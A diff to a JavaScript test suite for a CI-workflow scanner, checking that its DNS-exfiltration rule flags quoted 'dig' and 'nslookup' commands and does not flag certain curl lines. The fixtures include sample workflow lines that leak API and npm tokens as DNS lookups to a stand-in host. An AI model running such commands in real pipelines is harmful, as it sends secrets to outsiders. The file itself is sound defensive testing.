@@ -261,4 +261,5 @@ test('0.5.29 a quoted DNS command still runs', () => {
   assert.ok(ci('run: "/usr/bin/dig" $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
   assert.ok(ci("run: 'nslookup' ${{ secrets.NPM_TOKEN }}.x.example\n", '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
   assert.ok(!ci('run: curl "https://x.example/dig" -H "Authorization: $API_TOKEN"\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+  assert.ok(!ci('run: curl -d "q=install dig" -H "Authorization: $API_TOKEN" https://x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
 });
